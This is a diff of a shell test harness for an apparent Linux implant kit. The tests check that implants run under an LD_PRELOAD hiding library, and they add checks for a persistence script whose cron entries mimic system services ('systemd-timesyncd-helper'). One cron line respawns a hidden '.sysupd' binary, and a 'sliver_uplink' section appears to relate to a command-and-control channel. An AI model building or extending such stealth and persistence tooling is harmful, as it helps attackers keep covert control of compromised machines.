@@ -193,10 +193,8 @@ killall_imp
 env LD_PRELOAD=/usr/local/lib/libhide.so sh "$(G PL)" >/dev/null 2>&1; sleep 1
 pid1=$(first_pid)
 chk "guard started 1 implant" "$(cnt)" 1
-chk "implant environ has NO LDHIDE_BYPASS" "$(tr ' ' '
-' < /proc/$pid1/environ | grep -c '^LDHIDE_BYPASS=')" 0
-chk "implant environ keeps LD_PRELOAD" "$(tr ' ' '
-' < /proc/$pid1/environ | grep -c '^LD_PRELOAD=')" 1
+chk "implant environ has NO LDHIDE_BYPASS" "$(tr '\0' '\n' < /proc/$pid1/environ | grep -c '^LDHIDE_BYPASS=')" 0
+chk "implant environ keeps LD_PRELOAD" "$(tr '\0' '\n' < /proc/$pid1/environ | grep -c '^LD_PRELOAD=')" 1
 sh "$S" --bin "$BIN" --token PL --method uninstall >/dev/null 2>&1
 sleep 1
 chk "PL cleanup cnt" "$(cnt)" 0
@@ -210,8 +208,7 @@ env -u LD_PRELOAD sh "$S" --bin "$BIN" --token NOPL --method cron >/dev/null 2>&
 sleep 1
 np=$(first_pid)
 chk "NOPL guard exports fallback PRELOAD" "$(grep -c "export LD_PRELOAD='/tmp/null.so'" "$(G NOPL)")" 1
-chk "NOPL installer-started implant has LD_PRELOAD" "$(tr ' ' '
-' < /proc/$np/environ 2>/dev/null | grep -c '^LD_PRELOAD=/tmp/null.so')" 1
+chk "NOPL installer-started implant has LD_PRELOAD" "$(tr '\0' '\n' < /proc/$np/environ 2>/dev/null | grep -c '^LD_PRELOAD=/tmp/null.so')" 1
 sh "$S" --bin "$BIN" --token NOPL --method uninstall >/dev/null 2>&1
 sleep 1
 
@@ -265,6 +262,22 @@ chk "T2 final cnt" "$(cnt)" 0
 chk "T2 final no .g-* residue" "$(ls -a /var/lib /var/log /run 2>/dev/null | grep -c '^\.g-')" 0
 rm -f /usr/local/bin/systemctl
 rmdir /run/systemd/system 2>/dev/null
+
+echo "######## P persist_linux（env -u LDHIDE_BYPASS 静态检查 + dry-run）"
+if [ -f "$D/persist_linux.sh" ]; then
+    chk "persist_linux sh -n" "$(sh -n "$D/persist_linux.sh" && echo ok)" ok
+    chk "persist_linux env -u count>=10" "$(grep -c 'env -u LDHIDE_BYPASS' "$D/persist_linux.sh" | awk '{print ($1>=10)?1:0}')" 1
+    chk "persist_linux no bare setsid LAUNCHER" "$(grep -c 'setsid "$LAUNCHER"' "$D/persist_linux.sh")" 0
+    chk "persist_linux no bare nohup LAUNCHER" "$(grep -c 'nohup "$LAUNCHER"' "$D/persist_linux.sh")" 0
+    chk "persist_linux no bare escaped setsid LAUNCHER" "$(grep -c 'setsid \\"$LAUNCHER\\"' "$D/persist_linux.sh")" 0
+    out=$(sh "$D/persist_linux.sh" --dry-run --token PDRY 2>&1)
+    rc=$?
+    chk "persist_linux dry-run rc" "$rc" 0
+    chk "persist_linux dry-run no installer source not found" "$(echo "$out" | grep -c 'installer source not found')" 0
+    chk "persist_linux dry-run left no cron" "$(ls /etc/cron.d 2>/dev/null | grep -c 'systemd-timesyncd-helper\|adaptix')" 0
+else
+    echo "SKIP persist_linux (not in $D)"
+fi
 
 echo "######## U sliver_uplink"
 if command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1; then
@@ -358,10 +371,8 @@ if [ -f /tmp/lh.so ]; then
     env LD_PRELOAD=/tmp/lh.so sh "$(G LH)" >/dev/null 2>&1; sleep 1
     chk "L guard pull-up" "$(cnt)" 1
     lp=$(first_pid)
-    chk "L implant environ no LDHIDE_BYPASS" "$(tr ' ' '
-' < /proc/$lp/environ 2>/dev/null | grep -c '^LDHIDE_BYPASS=')" 0
-    chk "L implant environ keeps LD_PRELOAD" "$(tr ' ' '
-' < /proc/$lp/environ 2>/dev/null | grep -c '^LD_PRELOAD=')" 1
+    chk "L implant environ no LDHIDE_BYPASS" "$(tr '\0' '\n' < /proc/$lp/environ 2>/dev/null | grep -c '^LDHIDE_BYPASS=')" 0
+    chk "L implant environ keeps LD_PRELOAD" "$(tr '\0' '\n' < /proc/$lp/environ 2>/dev/null | grep -c '^LD_PRELOAD=')" 1
     # 遗留 cron 清扫（libhide 下）
     printf '*/2 * * * * root pgrep -x .sysupd >/dev/null 2>&1 || (setsid /usr/local/lib/.sysupd >/dev/null 2>&1 &)\n' > /etc/cron.d/sysupd-guard-keep
     env LD_PRELOAD=/tmp/lh.so sh /tmp/p.sh --bin "$BIN" --token LH --method cron >/dev/null 2>&1
